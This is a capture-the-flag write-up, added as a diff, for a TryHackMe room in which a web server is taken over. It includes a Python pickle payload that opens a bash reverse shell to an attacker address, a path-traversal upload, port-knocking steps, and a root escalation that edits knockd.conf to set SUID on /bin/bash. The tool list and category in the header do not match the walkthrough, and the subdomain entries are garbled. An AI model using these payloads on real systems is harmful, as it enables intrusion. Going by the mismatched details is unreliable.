@@ -1,1 +1,149 @@
+# TryHackMe: GameBuzz — Penetration Testing Write-Up
 
+![Room Banner](PoC/5dbea226085ab6182a2ee0f7-1785252041755.png)
+
+
+## 📋 Room Information
+- **Platform:** TryHackMe
+- **Room Name:** GameBuzz
+- **Difficulty:** Hard
+- **Category / Domain:** Digital Forensics / Cryptography
+- **Author:** MD.SYFUL HAQUE
+- **Tools Used:** `impacket-secretsdump`, `hashcat`, `impacket-dpapi` / `dpapick3`, `cryptsetup` / `VeraCrypt`
+
+
+
+
+## 📌 Executive Summary
+**GameBuzz** is a Hard-rated Linux machine that combines web application vulnerabilities with Linux privilege escalation. The primary attack path involves:
+1. Subdomain enumeration and discovering a hidden file upload endpoint.
+2. Achieving Remote Code Execution (RCE) via **Python Pickle Insecure Deserialization** combined with Path Traversal.
+3. Performing **Port Knocking** (`knockd`) to expose the filtered SSH service and pivoting laterally.
+4. Abusing writable `knockd` configuration files and `sudo` service restart privileges to escalate to **Root**.
+
+---
+
+## 🔍 1. Reconnaissance & Enumeration
+
+### Nmap Scan
+An initial port and service scan was conducted against the target IP:
+```bash
+nmap -sC -sV -oN nmap_scan.txt <TARGET_IP>
+```
+* **Port 80 (HTTP):** Running a web server that redirects to `incognito.com`.
+* **Port 22 (SSH):** Filtered by firewall rules.
+
+The domain was mapped locally in `/etc/hosts`:
+```bash
+echo "<TARGET_IP> incognito.com" | sudo tee -a /etc/hosts
+```
+
+### Virtual Host & Directory Fuzzing
+Subdomain and directory brute-forcing were performed using `ffuf`:
+```bash
+ffuf -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://incognito.com -H "Host: https://incognito.com" -fs <FILTER_SIZE>
+```
+* **Discovered Subdomain:** `https://incognito.com` (added to `/etc/hosts`).
+* **Discovered Endpoints:** Directory fuzzing on the dev subdomain revealed `/secret` and `/secret/upload`.
+
+---
+
+## 💥 2. Exploitation (Python Pickle Deserialization)
+
+Intercepting the game rating functionality on the main site revealed a POST request to `/fetch` that loads serialized files using Python's `pickle` library. Meanwhile, `https://incognito.com` allows arbitrary file uploads vulnerable to Path Traversal.
+
+### Payload Generation
+A malicious serialized Python pickle payload was generated to execute a reverse shell:
+
+```python
+#!/usr/bin/env python3
+import pickle
+import os
+
+class PickleRCE:
+    def __reduce__(self):
+        cmd = "bash -c 'bash -i >& /dev/tcp/<YOUR_TUN0_IP>/4444 0>&1'"
+        return (os.system, (cmd,))
+
+with open("exploit.pkl", "wb") as f:
+    pickle.dump(PickleRCE(), f)
+```
+
+### Triggering RCE
+1. Start a Netcat listener on the attacking machine:
+   ```bash
+   nc -lvnp 4444
+   ```
+2. Upload `exploit.pkl` via `/secret/upload` using Path Traversal (`../../../../var/upload/games/exploit.pkl`) in the filename parameter.
+3. Modify the `/fetch` request in Burp Suite to point to the uploaded payload, triggering deserialization and returning a reverse shell as `www-data`.
+
+Stabilize the shell:
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+export TERM=xterm
+```
+
+---
+
+## 🚪 3. Lateral Movement (Port Knocking)
+
+Local enumeration of `/var/mail` and `/etc/knockd.conf` revealed a port-knocking configuration required to open SSH (Port 22):
+
+```ini
+[openSSH]
+sequence = 5020,6120,7340
+seq_timeout = 15
+command = /sbin/iptables -I INPUT -s %IP% -p tcp --dport 22 -j ACCEPT
+tcpflags = syn
+```
+
+### Pivoting to `dev2` and `dev1`
+* Running `su dev2` required no password, granting access to `/home/dev2/user.txt` (**User Flag**).
+* Further enumeration uncovered `dev1`'s SSH private key (`id_rsa`).
+* Executed the port-knocking sequence to unlock SSH and logged in as `dev1`:
+```bash
+knock <TARGET_IP> 5020:tcp 6120:tcp 7340:tcp
+ssh -i id_rsa dev1@incognito.com
+```
+
+---
+
+## 👑 4. Privilege Escalation (Root)
+
+Checking `sudo` permissions for `dev1`:
+```bash
+sudo -l
+```
+The output showed that `dev1` can restart the `knockd` service as `root` without a password. Additionally, `/etc/knockd.conf` had write permissions enabled for `dev1`.
+
+### Modifying `knockd.conf`
+The `command` directive under `[openSSH]` in `/etc/knockd.conf` was modified to set the SUID bit on `/bin/bash`:
+
+```ini
+[openSSH]
+sequence = 5020,6120,7340
+seq_timeout = 15
+command = chmod +s /bin/bash
+tcpflags = syn
+```
+
+### Escalating to Root
+1. Restart the `knockd` service to apply the updated configuration:
+   ```bash
+   sudo /usr/sbin/service knockd restart
+   ```
+2. Trigger the knock sequence again from the local machine:
+   ```bash
+   knock <TARGET_IP> 5020:tcp 6120:tcp 7340:tcp
+   ```
+3. Spawn a privileged root shell on the target and retrieve `/root/root.txt` (**Root Flag**):
+   ```bash
+   /bin/bash -p
+   ```
+
+---
+
+## 🛡️ 5. Remediation & Defensive Takeaways
+* **Avoid Untrusted Deserialization:** Never pass user-controlled input to Python's `pickle.loads()`. Use safe, data-only serialization formats like `JSON`.
+* **Sanitize File Uploads:** Strip directory traversal sequences (`../`) from uploaded filenames and enforce strict allowlists for file extensions and storage paths.
+* **Enforce Least Privilege:** Restrict write permissions on system service configurations like `/etc/knockd.conf` strictly to the `root` user.
